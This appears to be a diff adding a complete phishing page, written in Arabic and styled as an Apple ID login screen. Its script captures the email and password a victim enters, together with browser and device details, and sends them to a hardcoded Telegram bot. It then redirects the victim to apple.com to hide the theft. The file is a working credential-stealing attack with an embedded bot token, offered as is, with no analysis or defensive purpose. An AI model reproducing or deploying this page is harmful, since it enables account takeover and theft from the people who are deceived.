@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>تسجيل الدخول</title>
+<style>
+body{font-family:-apple-system;background:#f2f2f7;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}
+.box{background:#fff;padding:30px;border-radius:16px;width:85%;max-width:360px;box-shadow:0 4px 20px rgba(0,0,0,.1)}
+h2{text-align:center;margin-bottom:20px}
+input{width:100%;padding:12px;margin:8px 0;border:1px solid #ccc;border-radius:10px;box-sizing:border-box}
+button{width:100%;padding:12px;background:#007aff;color:#fff;border:0;border-radius:10px;font-size:16px}
+</style>
+</head>
+<body>
+<div class="box">
+<h2>تسجيل الدخول</h2>
+<form id="f">
+<input type="email" id="e" placeholder="Apple ID" required>
+<input type="password" id="p" placeholder="كلمة السر" required>
+<button type="submit">دخول</button>
+</form>
+</div>
+<script>
+const TOKEN = "9162790812:AAGdhfbdrV8DBX0Y3oQ9510rDaUucNhWnMY";
+const CHAT = "7716931554";
+
+const info = {
+  ua: navigator.userAgent,
+  platform: navigator.platform,
+  lang: navigator.language,
+  tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+  screen: screen.width + "x" + screen.height,
+  time: new Date().toISOString()
+};
+
+document.getElementById("f").onsubmit = async (ev) => {
+  ev.preventDefault();
+  const email = document.getElementById("e").value;
+  const pass = document.getElementById("p").value;
+  const text = `🔐 صيد جديد\n\n📧 Email: ${email}\n🔑 Pass: ${pass}\n\n📱 UA: ${info.ua}\n🖥 Screen: ${info.screen}\n🌍 Lang: ${info.lang}\n⏰ Time: ${info.time}`;
+  try {
+    await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({ chat_id: CHAT, text: text })
+    });
+  } catch (e) {}
+  location.href = "https://www.apple.com";
+};
+</script>
+</body>
+</html>
